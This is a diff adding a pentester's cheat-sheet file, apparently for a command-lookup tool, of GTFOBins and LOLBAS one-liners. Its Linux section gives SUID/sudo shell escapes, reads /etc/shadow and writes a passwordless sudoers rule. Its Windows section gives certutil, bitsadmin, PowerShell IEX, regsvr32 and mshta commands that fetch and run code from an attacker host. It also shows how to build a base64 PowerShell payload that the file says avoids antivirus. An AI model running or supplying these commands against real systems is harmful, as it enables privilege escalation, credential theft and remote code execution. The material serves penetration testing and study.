@@ -1,0 +1,57 @@
+% lolbas, gtfobins, lolbins
+@ vars-common
+
+; Living-off-the-land one-liners that come up constantly. Full searchable lists:
+; GTFOBins https://gtfobins.github.io (unix)  LOLBAS https://lolbas-project.github.io (win)
+; For a SUID/sudo binary on Linux, look it up and use its shell/read/write entry.
+
+$ file: fdfind -t f -d 3 . 2>/dev/null
+
+; ---- Linux (GTFOBins patterns; prefix with sudo, or use when SUID) ----
+
+# shell from vim
+vim -c ':!/bin/sh'
+# shell from awk
+awk 'BEGIN{system("/bin/sh")}'
+# shell from find
+find . -exec /bin/sh \; -quit
+# shell from perl
+perl -e 'exec "/bin/sh";'
+# shell from python
+python3 -c 'import os;os.system("/bin/sh")'
+# shell from less/more/man (interactive: then type !/bin/sh)
+less /etc/profile
+
+# read a root-only file via a SUID reader
+sudo cat /etc/shadow; tail -c +1 /etc/shadow   # (if the reader is SUID)
+
+# write a file as root
+tee /etc/sudoers.d/pwn <<< '<user> ALL=(ALL) NOPASSWD:ALL'
+
+; ---- Windows (LOLBAS: download / exec / bypass) ----
+
+# download a file with certutil
+certutil -urlcache -split -f http://<attacker_ip>:8000/<file> C:\Windows\Temp\<file>
+
+# download with bitsadmin
+bitsadmin /transfer j http://<attacker_ip>:8000/<file> C:\Windows\Temp\<file>
+
+# download + run script in memory (PowerShell)
+powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://<attacker_ip>:8000/x.ps1')"
+
+# execute a remote scriptlet via regsvr32
+regsvr32 /s /n /u /i:http://<attacker_ip>:8000/x.sct scrobj.dll
+
+# execute a remote HTA via mshta
+mshta http://<attacker_ip>:8000/x.hta
+
+# run a DLL export proxied through rundll32
+rundll32 C:\Windows\Temp\x.dll,EntryPoint
+
+# base64-encoded PowerShell (avoids quoting/AV on the command line)
+powershell -nop -enc <base64_utf16le>
+
+; ---- Build an encoded PowerShell payload on Linux ----
+
+# UTF-16LE base64 that -enc expects
+echo -n 'IEX(New-Object Net.WebClient).DownloadString("http://<attacker_ip>:8000/x.ps1")' | iconv -t UTF-16LE | base64 -w0
